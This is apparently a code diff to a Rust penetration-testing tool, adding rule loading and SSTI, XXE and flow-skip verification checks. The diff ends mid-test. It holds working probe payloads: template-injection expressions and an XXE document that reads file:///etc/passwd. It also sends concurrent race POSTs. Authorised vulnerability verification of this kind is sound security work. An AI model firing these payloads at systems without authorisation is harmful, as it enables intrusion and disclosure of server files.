@@ -71,6 +71,10 @@ enum Command {
     ValidateGet { campaign: PathBuf, hypothesis_id: String, path: String },
     /// Generate STATE/REPORT.md and ./REPORT.md with findings, chains and verification runs (deterministic, no LLM).
     Report { campaign: PathBuf, #[arg(long)] out: Option<PathBuf> },
+    /// Load business-logic rules from a JSON file into this campaign.
+    LoadRules { campaign: PathBuf, file: PathBuf },
+    /// List loaded business-logic rules.
+    ListRules { campaign: PathBuf },
     /// Create a test principal (alias/role/transport). Credential value is never passed on the CLI.
     Authenticate { campaign: PathBuf, alias: String, role: String, #[arg(long, default_value="none")] transport: AuthTransport, #[arg(long)] secret_ref: Option<String> },
     /// Verify a principal's identity (marks identity_verified after the caller proves it out of band).
@@ -214,11 +218,13 @@ enum VerificationResult { Confirmed, Refuted, Inconclusive, Blocked }
 #[derive(Debug, Clone, Serialize, Deserialize)]
 struct Chain { id: String, name: String, finding_ids: Vec<String>, combined_severity: Severity, created_at: DateTime<Utc> }
 #[derive(Debug, Clone, Serialize, Deserialize)]
+struct Rule { id: String, kind: String, path: String, #[serde(default)] body: Option<String>, #[serde(default)] concurrency: Option<usize>, #[serde(default)] content_type: Option<String>, #[serde(default)] requires: Option<String>, created_at: DateTime<Utc> }
+#[derive(Debug, Clone, Serialize, Deserialize)]
 #[allow(dead_code)]
 struct ChainEdge { chain_id: String, finding_id: String, evidence_id: String, description: String, created_at: DateTime<Utc> }
 #[derive(Debug, Clone, Copy, Serialize, Deserialize, PartialEq, Eq, clap::ValueEnum)]
 #[serde(rename_all="snake_case")]
-enum VerificationClass { Bola, AuthBypass, MassAssignment, OpenRedirect, Upload, ReverseShell, Xss, Sqli, Ssrf, InfoLeak, OtpReplay, Csrf, Race, Other }
+enum VerificationClass { Bola, AuthBypass, MassAssignment, OpenRedirect, Upload, ReverseShell, Xss, Sqli, Ssrf, InfoLeak, OtpReplay, Csrf, Race, Ssti, Xxe, FlowSkip, Other }
 fn class_tag(c: VerificationClass) -> Option<&'static str> {
     match c {
         VerificationClass::Xss => Some("xss"),
@@ -229,6 +235,9 @@ fn class_tag(c: VerificationClass) -> Option<&'static str> {
         VerificationClass::Sqli => Some("sqli"),
         VerificationClass::Ssrf => Some("ssrf"),
         VerificationClass::Race => Some("race"),
+        VerificationClass::Ssti => Some("ssti"),
+        VerificationClass::Xxe => Some("xxe"),
+        VerificationClass::FlowSkip => Some("flow_skip"),
         _ => None,
     }
 }
@@ -272,6 +281,9 @@ impl VerificationClass {
             Self::AuthBypass | Self::Bola | Self::MassAssignment | Self::Upload | Self::Ssrf | Self::OtpReplay => Severity::High,
             Self::Xss | Self::OpenRedirect | Self::InfoLeak | Self::Csrf => Severity::Medium,
             Self::Race => Severity::High,
+            Self::Ssti => Severity::High,
+            Self::Xxe => Severity::High,
+            Self::FlowSkip => Severity::High,
             Self::Other => Severity::Low,
         }
     }
@@ -318,7 +330,7 @@ impl Campaign {
         (&lock).sync_all()?;
         let db=Connection::open(root.join("campaign.sqlite3"))?;
         db.pragma_update(None,"journal_mode","WAL")?; db.pragma_update(None,"foreign_keys","ON")?; db.busy_timeout(std::time::Duration::from_secs(3))?;
-        db.execute_batch("CREATE TABLE IF NOT EXISTS state (key TEXT PRIMARY KEY, value TEXT NOT NULL); CREATE TABLE IF NOT EXISTS events (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS actions (id TEXT PRIMARY KEY, idempotency_key TEXT NOT NULL UNIQUE, payload TEXT NOT NULL, state TEXT NOT NULL); CREATE TABLE IF NOT EXISTS action_keys (idempotency_key TEXT PRIMARY KEY, action_id TEXT NOT NULL UNIQUE REFERENCES actions(id) ON DELETE CASCADE, state TEXT NOT NULL); CREATE TABLE IF NOT EXISTS evidence (id TEXT PRIMARY KEY, payload TEXT NOT NULL, route_like_strings TEXT NOT NULL DEFAULT '[]', code_signals TEXT NOT NULL DEFAULT '[]', created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS hypotheses (id TEXT PRIMARY KEY, payload TEXT NOT NULL, status TEXT NOT NULL, priority INTEGER NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS findings (id TEXT PRIMARY KEY, fingerprint TEXT NOT NULL UNIQUE, payload TEXT NOT NULL, severity TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS principals (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS capabilities (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS objects (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS verification_runs (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS chains (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS chain_edges (id INTEGER PRIMARY KEY AUTOINCREMENT, chain_id TEXT NOT NULL, finding_id TEXT NOT NULL, evidence_id TEXT NOT NULL, description TEXT NOT NULL, created_at TEXT NOT NULL);")?;
+        db.execute_batch("CREATE TABLE IF NOT EXISTS state (key TEXT PRIMARY KEY, value TEXT NOT NULL); CREATE TABLE IF NOT EXISTS events (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS actions (id TEXT PRIMARY KEY, idempotency_key TEXT NOT NULL UNIQUE, payload TEXT NOT NULL, state TEXT NOT NULL); CREATE TABLE IF NOT EXISTS action_keys (idempotency_key TEXT PRIMARY KEY, action_id TEXT NOT NULL UNIQUE REFERENCES actions(id) ON DELETE CASCADE, state TEXT NOT NULL); CREATE TABLE IF NOT EXISTS evidence (id TEXT PRIMARY KEY, payload TEXT NOT NULL, route_like_strings TEXT NOT NULL DEFAULT '[]', code_signals TEXT NOT NULL DEFAULT '[]', created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS hypotheses (id TEXT PRIMARY KEY, payload TEXT NOT NULL, status TEXT NOT NULL, priority INTEGER NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS findings (id TEXT PRIMARY KEY, fingerprint TEXT NOT NULL UNIQUE, payload TEXT NOT NULL, severity TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS principals (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS capabilities (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS objects (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS verification_runs (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS chains (id TEXT PRIMARY KEY, payload TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS chain_edges (id INTEGER PRIMARY KEY AUTOINCREMENT, chain_id TEXT NOT NULL, finding_id TEXT NOT NULL, evidence_id TEXT NOT NULL, description TEXT NOT NULL, created_at TEXT NOT NULL); CREATE TABLE IF NOT EXISTS rules (id TEXT PRIMARY KEY, payload TEXT NOT NULL, kind TEXT NOT NULL, path TEXT NOT NULL, created_at TEXT NOT NULL);")?;
         tighten_campaign(&root);
         Ok(Self{root,db,_lock:lock})
     }
@@ -863,6 +875,9 @@ impl Campaign {
             VerificationClass::OtpReplay=>self.verify_otp_replay(path)?,
             VerificationClass::Csrf=>self.verify_csrf(path)?,
             VerificationClass::Race=>self.verify_race(path)?,
+            VerificationClass::Ssti=>self.verify_ssti(path)?,
+            VerificationClass::Xxe=>self.verify_xxe(path)?,
+            VerificationClass::FlowSkip=>self.verify_flow_skip(path)?,
             VerificationClass::Other=>self.verify_other(path)?,
         };
         let rerun_count=1;
@@ -1306,18 +1321,26 @@ impl Campaign {
                 "race test skipped: mode does not allow active probing".into()
             ));
         }
-        let body=std::env::var("DANY_RACE_BODY").unwrap_or_default();
+        let rule = self.find_rule("once_only", path)?;
+        let env_body = std::env::var("DANY_RACE_BODY").unwrap_or_default();
+        let body = match &rule {
+            Some(r) => r.body.clone().filter(|b|!b.trim().is_empty()).unwrap_or(env_body),
+            None => env_body,
+        };
         if body.trim().is_empty() {
             return Ok((
-                format!("POST {} (DANY_RACE_BODY not set)",path),
+                format!("POST {} (no once_only rule and DANY_RACE_BODY not set)",path),
                 "N/A".into(), "N/A".into(), path.to_owned(), "request body".into(),
                 VerificationResult::Inconclusive,
-                "race test requires DANY_RACE_BODY env var with a valid request body".into()
+                format!("race test requires either a once_only rule for {} or DANY_RACE_BODY env var with a valid request body",path)
             ));
         }
-        let ct=std::env::var("DANY_RACE_CONTENT_TYPE").unwrap_or_else(|_|"application/json".into());
+        let ct = rule.as_ref().and_then(|r|r.content_type.clone())
+            .unwrap_or_else(|| std::env::var("DANY_RACE_CONTENT_TYPE").unwrap_or_else(|_|"application/json".into()));
         let alias=self.get_principal_alias("")?;
-        let concurrency:usize=std::env::var("DANY_RACE_CONCURRENCY").ok().and_then(|v|v.parse().ok()).unwrap_or(5);
+        let concurrency:usize = rule.as_ref().and_then(|r|r.concurrency)
+            .or_else(|| std::env::var("DANY_RACE_CONCURRENCY").ok().and_then(|v|v.parse().ok()))
+            .unwrap_or(5);
         let statuses=self.race_post_concurrent(path,&body,&ct,concurrency,alias.as_deref())?;
         let ok_count=statuses.iter().filter(|st|matches!(**st,200|201|204)).count();
         if ok_count==0 {
@@ -1351,6 +1374,165 @@ impl Campaign {
             "concurrent requests on once-only endpoint".into(),
             result,
             detail
+        ))
+    }
+    fn verify_ssti(&self,path:&str)->Result<(String,String,String,String,String,VerificationResult,String)>{
+        let base=path.split('?').next().unwrap_or(path);
+        let baseline=self.dispatch_get(base,None)?;
+        // Multiple template engine payloads; each paired with an unlikely-to-collide expected output.
+        // Confirm only if the computed value appears and was not in the baseline (filters reflection & coincidence).
+        let payloads: &[(&str, &str, &str)] = &[
+            ("jinja-string-repeat", "{{7*'7'}}", "7777777"),
+            ("jinja-numeric", "{{7*7*7*7}}", "2401"),
+            ("freemarker", "${7*7*7*7}", "2401"),
+            ("erb", "<%= 7*7*7*7 %>", "2401"),
+            ("velocity", "#set($x=7*7*7*7)$x", "2401"),
+        ];
+        let mut hits:Vec<String>=Vec::new();
+        for (label, payload, expected) in payloads {
+            let test_path = format!("{}?q={}", base, url_escape(payload));
+            if let Ok(resp) = self.dispatch_get(&test_path, None) {
+                if resp.status==200 && resp.body.contains(expected) && !baseline.body.contains(expected) {
+                    hits.push(format!("{} → {}", label, expected));
+                }
+            }
+        }
+        let confirmed = !hits.is_empty();
+        let result = if confirmed { VerificationResult::Confirmed } else { VerificationResult::Inconclusive };
+        let detail = if confirmed {
+            format!("SSTI payloads evaluated: {}", hits.join("; "))
+        } else {
+            format!("No SSTI payload produced a computed value absent from baseline (baseline HTTP {})", baseline.status)
+        };
+        Ok((
+            format!("GET {} baseline", base),
+            format!("GET {} with template payload", base),
+            format!("GET {} without payload", base),
+            base.to_owned(),
+            "template expression evaluation".into(),
+            result,
+            detail
+        ))
+    }
+    fn verify_xxe(&self,path:&str)->Result<(String,String,String,String,String,VerificationResult,String)>{
+        let m=self.manifest()?;
+        if !m.mode.allows_active_probing() {
+            return Ok((
+                format!("POST {} (skipped: mode does not allow active probing)",path),
+                "N/A".into(), "N/A".into(), path.to_owned(), "mutation scope".into(),
+                VerificationResult::Blocked,
+                "xxe test skipped: mode does not allow active probing".into()
+            ));
+        }
+        let alias=self.get_principal_alias("")?;
+        let baseline_xml = r#"<?xml version="1.0" encoding="UTF-8"?><data>hello</data>"#;
+        let baseline = self.dispatch("POST", path, alias.as_deref(), None, Some(baseline_xml), Some("application/xml"))?;
+        if !matches!(baseline.status,200|201|204) {
+            // Try text/xml as baseline content type
+            let baseline2 = self.dispatch("POST", path, alias.as_deref(), None, Some(baseline_xml), Some("text/xml"))?;
+            if !matches!(baseline2.status,200|201|204) {
+                return Ok((
+                    format!("POST {} baseline XML (application/xml -> HTTP {})",path,baseline.status),
+                    format!("POST {} XXE payload (text/xml also HTTP {})",path,baseline2.status),
+                    "N/A".into(),
+                    path.to_owned(),
+                    "XML endpoint acceptance".into(),
+                    VerificationResult::Inconclusive,
+                    format!("Endpoint did not accept benign XML (application/xml -> HTTP {}, text/xml -> HTTP {}); may not be XML-capable",baseline.status,baseline2.status)
+                ));
+            }
+        }
+        let xxe_xml = r#"<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><data>&xxe;</data>"#;
+        let mut xxe_resp_opt: Option<(String, DispatchObservation)> = None;
+        for ct in ["application/xml", "text/xml"] {
+            if let Ok(r) = self.dispatch("POST", path, alias.as_deref(), None, Some(xxe_xml), Some(ct)) {
+                if matches!(r.status,200|201|204) {
+                    xxe_resp_opt = Some((ct.to_string(), r));
+                    break;
+                }
+            }
+        }
+        let Some((ct_used, xxe_resp)) = xxe_resp_opt else {
+            return Ok((
+                format!("POST {} baseline XML",path),
+                format!("POST {} XXE payload (neither content type accepted)",path),
+                "N/A".into(),
+                path.to_owned(),
+                "XXE expansion".into(),
+                VerificationResult::Inconclusive,
+                "XXE payload was not accepted by endpoint".into()
+            ));
+        };
+        let leaked = xxe_resp.body.contains("root:x:0:0") && !baseline.body.contains("root:x:0:0");
+        let confirmed = leaked;
+        let result = if confirmed { VerificationResult::Confirmed } else { VerificationResult::Inconclusive };
+        let detail = if confirmed {
+            format!("XXE via {} -> HTTP {} bytes={}; response contained /etc/passwd marker root:x:0:0 (absent from benign XML baseline)", ct_used, xxe_resp.status, xxe_resp.bytes_read)
+        } else {
+            format!("XXE via {} -> HTTP {} bytes={}; response did NOT contain /etc/passwd marker root:x:0:0 (baseline had it={})", ct_used, xxe_resp.status, xxe_resp.bytes_read, baseline.body.contains("root:x:0:0"))
+        };
+        Ok((
+            format!("POST {} baseline benign XML",path),
+            format!("POST {} XXE payload {}",path,ct_used),
+            format!("POST {} benign XML control",path),
+            path.to_owned(),
+            "XML external entity expansion of file:///etc/passwd".into(),
+            result,
+            detail
+        ))
+    }
+    fn verify_flow_skip(&self,path:&str)->Result<(String,String,String,String,String,VerificationResult,String)>{
+        let m=self.manifest()?;
+        if !m.mode.allows_active_probing() {
+            return Ok((
+                format!("POST {} (skipped: mode does not allow active probing)",path),
+                "N/A".into(), "N/A".into(), path.to_owned(), "mutation scope".into(),
+                VerificationResult::Blocked,
+                "flow-skip test skipped: mode does not allow active probing".into()
+            ));
+        }
+        let rule = match self.find_rule("flow", path)? {
+            Some(r) => r,
+            None => return Ok((
+                format!("POST {} (no flow rule)",path),
+                "N/A".into(), "N/A".into(), path.to_owned(), "flow rule".into(),
+                VerificationResult::Inconclusive,
+                "flow-skip test requires a flow rule for this path".into()
+            )),
+        };
+        let body = match rule.body.clone().filter(|b|!b.trim().is_empty()) {
+            Some(b) => b,
+            None => return Ok((
+                format!("POST {} (flow rule without body)",path),
+                "N/A".into(), "N/A".into(), path.to_owned(), "request body".into(),
+                VerificationResult::Inconclusive,
+                "flow-skip test requires the flow rule to declare a request body".into()
+            )),
+        };
+        let ct = rule.content_type.clone().unwrap_or_else(||"application/json".into());
+        let requires_label = rule.requires.clone().unwrap_or_else(||"unspecified prerequisite".into());
+        let alias=self.get_principal_alias("")?;
+        let resp = self.dispatch("POST", path, alias.as_deref(), None, Some(&body), Some(&ct))?;
+        let accepted = matches!(resp.status,200|201|204);
+        if accepted {
+            return Ok((
+                format!("POST {} with flow body (no prerequisite called)",path),
+                format!("POST {} after calling {} (N/A)",path,requires_label),
+                format!("control POST without body for {}",path),
+                path.to_owned(),
+                format!("endpoint should reject direct POST without prior {}",requires_label),
+                VerificationResult::Confirmed,
+                format!("Flow skip at {}: direct POST returned HTTP {} without calling prerequisite {}; declared flow not enforced",path,resp.status,requires_label)
+            ));
+        }
+        Ok((
+            format!("POST {} with flow body (no prerequisite)",path),
+            format!("POST {} after calling {} (N/A)",path,requires_label),
+            format!("control POST without body for {}",path),
+            path.to_owned(),
+            format!("endpoint should reject direct POST without prior {}",requires_label),
+            VerificationResult::Inconclusive,
+            format!("Flow enforced at {}: direct POST returned HTTP {} (rejected); prerequisite {} appears required",path,resp.status,requires_label)
         ))
     }
     fn verify_other(&self,path:&str)->Result<(String,String,String,String,String,VerificationResult,String)>{
@@ -1404,6 +1586,9 @@ impl Campaign {
             VerificationClass::Csrf=>(CapabilityKind::WriteObject,format!("state change at {}",path)),
             VerificationClass::InfoLeak=>(CapabilityKind::ReadObject,format!("internals at {}",path)),
             VerificationClass::Race=>(CapabilityKind::WriteObject,format!("double effect at {}",path)),
+            VerificationClass::Ssti=>(CapabilityKind::CodeExec,format!("template code execution at {}",path)),
+            VerificationClass::Xxe=>(CapabilityKind::FileRead,format!("file read via XXE at {}",path)),
+            VerificationClass::FlowSkip=>(CapabilityKind::WriteObject,format!("state change without flow at {}",path)),
             VerificationClass::Other=>(CapabilityKind::ReadObject,format!("object at {}",path)),
         };
         let alias=self.get_principal_alias("")?;
@@ -1430,38 +1615,66 @@ impl Campaign {
         let _ = cap_id;
         Ok(())
     }
+    fn finding_by_id(&self,id:&str)->Result<Option<Finding>>{
+        let mut stmt=self.db.prepare("SELECT payload FROM findings WHERE id=?1")?;
+        let raw:Option<String>=stmt.query_row([id],|r|r.get(0)).optional()?;
+        match raw {
+            Some(r)=>Ok(Some(serde_json::from_str::<Finding>(&r).map_err(anyhow::Error::from)?)),
+            None=>Ok(None),
+        }
+    }
     fn ensure_chain_for(&self,parent_finding:&str,current_finding:Option<&str>,severity:Severity)->Result<String>{
-        let mut existing: Option<(String, Vec<String>)> = None;
-        {
+        let all_chains: Vec<Chain> = {
             let mut stmt=self.db.prepare("SELECT payload FROM chains")?;
             let rows=stmt.query_map([],|r|r.get::<_,String>(0))?;
-            let chains:Vec<Chain>=rows.map(|row|serde_json::from_str::<Chain>(&row?).map_err(anyhow::Error::from)).collect::<Result<Vec<_>,_>>()?;
-            for ch in chains {
-                if ch.finding_ids.iter().any(|f| f.as_str() == parent_finding) {
-                    existing=Some((ch.id, ch.finding_ids));
-                    break;
+            rows.map(|row|serde_json::from_str::<Chain>(&row?).map_err(anyhow::Error::from)).collect::<Result<Vec<_>,_>>()?
+        };
+        let parent_chain = all_chains.iter().find(|c| c.finding_ids.iter().any(|f| f.as_str() == parent_finding)).cloned();
+        let current_chain = current_finding.and_then(|cf| {
+            all_chains.iter().find(|c| c.finding_ids.iter().any(|f| f.as_str() == cf) && c.finding_ids.iter().all(|f| f.as_str() != parent_finding)).cloned()
+        });
+        let (chain_id, finding_ids) = match (&parent_chain, &current_chain) {
+            (Some(pc), _) => {
+                let mut ids = pc.finding_ids.clone();
+                if let Some(cf) = current_finding {
+                    if !ids.iter().any(|f| f.as_str() == cf) { ids.push(cf.to_string()); }
                 }
+                if let Some(cc) = &current_chain {
+                    for f in &cc.finding_ids { if !ids.iter().any(|x| x == f) { ids.push(f.clone()); } }
+                    let _ = self.db.execute("UPDATE chain_edges SET chain_id=?1 WHERE chain_id=?2", params![pc.id, cc.id]);
+                    let _ = self.db.execute("DELETE FROM chains WHERE id=?1", params![cc.id]);
+                }
+                (pc.id.clone(), ids)
             }
-        }
-        let (chain_id, mut finding_ids) = match existing {
-            Some((id, ids)) => (id, ids),
-            None => {
+            (None, Some(cc)) => {
+                let mut ids = vec![parent_finding.to_string()];
+                for f in &cc.finding_ids { if !ids.iter().any(|x| x == f) { ids.push(f.clone()); } }
+                if let Some(cf) = current_finding { if !ids.iter().any(|f| f.as_str() == cf) { ids.push(cf.to_string()); } }
+                (cc.id.clone(), ids)
+            }
+            (None, None) => {
                 let id=self.create_chain(format!("chain-via-{}",parent_finding), vec![parent_finding.to_string()], severity)?;
-                (id, vec![parent_finding.to_string()])
+                let mut ids = vec![parent_finding.to_string()];
+                if let Some(cf) = current_finding { ids.push(cf.to_string()); }
+                (id, ids)
             }
         };
-        if let Some(cur)=current_finding {
-            if !finding_ids.iter().any(|f| f.as_str() == cur) {
-                finding_ids.push(cur.to_string());
-                let mut stmt=self.db.prepare("SELECT payload FROM chains WHERE id=?1")?;
-                let raw:Option<String>=stmt.query_row([&chain_id],|r|r.get(0)).optional()?;
-                if let Some(raw)=raw {
-                    let mut ch:Chain=serde_json::from_str(&raw)?;
-                    ch.finding_ids=finding_ids;
-                    ch.combined_severity=severity;
-                    self.db.execute("UPDATE chains SET payload=?2 WHERE id=?1",params![chain_id,serde_json::to_string(&ch)?])?;
-                }
+        // Combined severity = worst finding in chain (Critical > High > Medium > Low)
+        let mut rank = 3u8;
+        for fid in &finding_ids {
+            if let Some(f) = self.finding_by_id(fid)? {
+                let r = match f.severity { Severity::Critical=>0u8, Severity::High=>1, Severity::Medium=>2, Severity::Low=>3 };
+                rank = rank.min(r);
             }
+        }
+        let combined = match rank { 0=>Severity::Critical, 1=>Severity::High, 2=>Severity::Medium, _=>Severity::Low };
+        let mut stmt=self.db.prepare("SELECT payload FROM chains WHERE id=?1")?;
+        let raw:Option<String>=stmt.query_row([&chain_id],|r|r.get(0)).optional()?;
+        if let Some(raw)=raw {
+            let mut ch:Chain=serde_json::from_str(&raw)?;
+            ch.finding_ids=finding_ids;
+            ch.combined_severity=combined;
+            self.db.execute("UPDATE chains SET payload=?2 WHERE id=?1",params![chain_id,serde_json::to_string(&ch)?])?;
         }
         Ok(chain_id)
     }
@@ -1605,8 +1818,10 @@ impl Campaign {
                         created+=1;
                     }
                     VerificationClass::Race=>{
-                        if std::env::var("DANY_RACE_BODY").ok().filter(|b|!b.trim().is_empty()).is_none() {
-                            println!("hunt: skip Race on {route}: DANY_RACE_BODY not set");
+                        let has_rule = self.find_rule("once_only", route)?.and_then(|r|r.body).filter(|b|!b.trim().is_empty()).is_some();
+                        let has_env = std::env::var("DANY_RACE_BODY").ok().filter(|b|!b.trim().is_empty()).is_some();
+                        if !has_rule && !has_env {
+                            println!("hunt: skip Race on {route}: no once_only rule and DANY_RACE_BODY not set");
                             continue;
                         }
                         let claim=format!("Race condition at {route}: concurrent POSTs on a once-only endpoint yield >1 success");
@@ -1614,6 +1829,36 @@ impl Campaign {
                             "attacker".into(),route.clone(),"POST".into(),"class:race".into(),"only one POST succeeds".into(),
                             "multiple concurrent POSTs succeed".into(),"only one POST succeeds".into(),
                             "verify_class race".into(),"mutation".into(),vec![],Some("write_object".into()),None)?;
+                        created+=1;
+                    }
+                    VerificationClass::Ssti=>{
+                        let claim=format!("SSTI at {route}: template expression payload evaluates to computed value absent from baseline");
+                        self.hypothesize_core(claim,vec![eid.clone()],vec![],70,"Template payloads are reflected raw without evaluation".into(),
+                            "attacker".into(),route.clone(),"GET".into(),"class:ssti".into(),"template payloads stay inert".into(),
+                            "7*7*7*7 evaluates to 2401 in response".into(),"payload reflected raw".into(),
+                            "verify_class ssti".into(),"read_only".into(),vec![],Some("code_exec".into()),None)?;
+                        created+=1;
+                    }
+                    VerificationClass::Xxe=>{
+                        let claim=format!("XXE at {route}: XML entity expands to read file:///etc/passwd content");
+                        self.hypothesize_core(claim,vec![eid.clone()],vec![],70,"XML parser rejects external entities or response does not reflect them".into(),
+                            "attacker".into(),route.clone(),"POST".into(),"class:xxe".into(),"XML entities do not expand to file content".into(),
+                            "root:x:0:0 appears in XXE response but not benign baseline".into(),"no passwd marker leak".into(),
+                            "verify_class xxe".into(),"mutation".into(),vec![],Some("file_read".into()),None)?;
+                        created+=1;
+                    }
+                    VerificationClass::FlowSkip=>{
+                        let flow_rule = self.find_rule("flow", route)?;
+                        let has_body = flow_rule.as_ref().and_then(|r|r.body.as_ref()).filter(|b|!b.trim().is_empty()).is_some();
+                        if !has_body {
+                            println!("hunt: skip FlowSkip on {route}: no flow rule with body");
+                            continue;
+                        }
+                        let requires = flow_rule.as_ref().and_then(|r|r.requires.clone()).unwrap_or_else(||"unspecified".into());
+                        let claim=format!("Flow skip at {route}: endpoint accepts direct POST without declared prerequisite {}",requires);
+                        self.hypothesize_core(claim,vec![eid.clone()],vec![],75,format!("Endpoint rejects direct POST; requires {} before accepting",requires),
+                            "attacker".into(),route.clone(),"POST".into(),"class:flow_skip".into(),format!("endpoint must require prior {}",requires),
+                            format!("direct POST returns HTTP 2xx without {}",requires),format!("direct POST returns HTTP 4xx"),"verify_class flow_skip".into(),"mutation".into(),vec![],Some("write_object".into()),None)?;
                         created+=1;
                     }
                     _=>{}
@@ -1831,6 +2076,49 @@ impl Campaign {
         }
         Ok(state_path)
     }
+    fn load_rules(&self,file:&Path)->Result<usize>{
+        let raw=fs::read_to_string(file).with_context(||format!("rule file not readable: {}",file.display()))?;
+        let value:serde_json::Value=serde_json::from_str(&raw).context("rule file is not valid JSON")?;
+        let items:Vec<serde_json::Value> = if let Some(arr)=value.as_array() { arr.clone() }
+            else if let Some(arr)=value.get("rules").and_then(|v|v.as_array()) { arr.clone() }
+            else { bail!("rule file must be a JSON array or an object with a 'rules' array") };
+        let tx=self.db.unchecked_transaction()?;
+        let mut count=0usize;
+        for item in items {
+            let kind=item.get("kind").and_then(|v|v.as_str()).ok_or_else(||anyhow::anyhow!("rule missing 'kind'"))?.to_string();
+            let path=item.get("path").and_then(|v|v.as_str()).ok_or_else(||anyhow::anyhow!("rule missing 'path'"))?.to_string();
+            if kind.trim().is_empty() || path.trim().is_empty() { bail!("rule kind and path cannot be empty") }
+            let rule=Rule{
+                id:Uuid::new_v4().to_string(),
+                kind:sanitize_text(&kind),
+                path:path.clone(),
+                body:item.get("body").and_then(|v|v.as_str()).map(|b|b.to_string()),
+                concurrency:item.get("concurrency").and_then(|v|v.as_u64()).map(|n|n as usize),
+                content_type:item.get("content_type").and_then(|v|v.as_str()).map(|c|c.to_string()),
+                requires:item.get("requires").and_then(|v|v.as_str()).map(|r|r.to_string()),
+                created_at:Utc::now(),
+            };
+            tx.execute("INSERT INTO rules(id,payload,kind,path,created_at) VALUES(?1,?2,?3,?4,?5)",
+                params![rule.id,serde_json::to_string(&rule)?,rule.kind,rule.path,rule.created_at.to_rfc3339()])?;
+            count+=1;
+        }
+        tx.commit()?;
+        Ok(count)
+    }
+    fn list_rules(&self)->Result<Vec<Rule>>{
+        let mut stmt=self.db.prepare("SELECT payload FROM rules ORDER BY path,kind,created_at")?;
+        let rows=stmt.query_map([],|r|r.get::<_,String>(0))?;
+        rows.map(|row|serde_json::from_str::<Rule>(&row?).map_err(anyhow::Error::from)).collect()
+    }
+    fn find_rule(&self,kind:&str,path:&str)->Result<Option<Rule>>{
+        let mut stmt=self.db.prepare("SELECT payload FROM rules WHERE kind=?1 AND path=?2 ORDER BY created_at")?;
+        let rows=stmt.query_map([kind,path],|r|r.get::<_,String>(0))?;
+        for row in rows {
+            let r:Rule=serde_json::from_str(&row?).map_err(anyhow::Error::from)?;
+            return Ok(Some(r));
+        }
+        Ok(None)
+    }
     fn next_hypothesis(&self)->Result<Option<Hypothesis>>{
         // Serialize slot counting, selection and transition in one SQLite transaction.
         let tx=self.db.unchecked_transaction()?;
@@ -1950,6 +2238,8 @@ fn main()->Result<()>{
         },
         Command::ValidateGet{campaign,hypothesis_id,path}=>{Campaign::open(&campaign)?.validate_get(&hypothesis_id,&path)?;},
         Command::Report{campaign,out}=>{let path=Campaign::open(&campaign)?.report(out.as_deref())?;println!("Report written: {}",path.display());if let Some(o)=&out{println!("Additional copy: {}",o.display());}},
+        Command::LoadRules{campaign,file}=>{let n=Campaign::open(&campaign)?.load_rules(&file)?;println!("Loaded {} rule(s)",n);},
+        Command::ListRules{campaign}=>{let rules=Campaign::open(&campaign)?.list_rules()?;println!("{}",serde_json::to_string_pretty(&rules)?);},
         Command::Authenticate{campaign,alias,role,transport,secret_ref}=>{Campaign::open(&campaign)?.create_principal(alias,role,transport,secret_ref)?;},
         Command::VerifyPrincipal{campaign,alias}=>{Campaign::open(&campaign)?.verify_principal_identity(alias)?;},
         Command::Dispatch{campaign,method,path,principal,body,content_type}=>{let obs=Campaign::open(&campaign)?.dispatch(&method,&path,principal.as_deref(),None,body.as_deref(),content_type.as_deref())?;println!("{:?}",obs);},
@@ -2436,6 +2726,24 @@ mod tests {
         assert_eq!(Severity::from_u8(3), Severity::Low);
     }
     #[test]
+    fn ensure_chain_for_merges_and_propagates_critical_severity() {
+        let (_t,p)=new_campaign(); let c=Campaign::open(&p).unwrap();
+        let vr=c.create_verification_run("hyp1".into(), "b".into(), "p".into(), "n".into(), "s".into(), "d".into(), VerificationResult::Confirmed, 1, Severity::Critical).unwrap();
+        let f_sqli=c.create_finding("Sqli:/search:1".into(),"Sqli".into(),"Sqli at /search".into(),Severity::Critical,"/search".into(),vr.clone(),"d".into()).unwrap();
+        let f_ab=c.create_finding("AuthBypass:/protected:2".into(),"AuthBypass".into(),"AuthBypass at /protected".into(),Severity::High,"/protected".into(),vr.clone(),"d".into()).unwrap();
+        let f_xss=c.create_finding("Xss:/search:3".into(),"Xss".into(),"Xss at /search".into(),Severity::Medium,"/search".into(),vr.clone(),"d".into()).unwrap();
+        // Bug-trigger order: authbypass->xss first (creates chain), then sqli->authbypass should merge
+        let c1 = c.ensure_chain_for(&f_ab, Some(&f_xss), Severity::High).unwrap();
+        let c2 = c.ensure_chain_for(&f_sqli, Some(&f_ab), Severity::High).unwrap();
+        assert_eq!(c1, c2, "must merge into chain containing authbypass (prepend sqli)");
+        let raw:String=c.db.query_row("SELECT payload FROM chains WHERE id=?1",[&c1],|r|r.get(0)).unwrap();
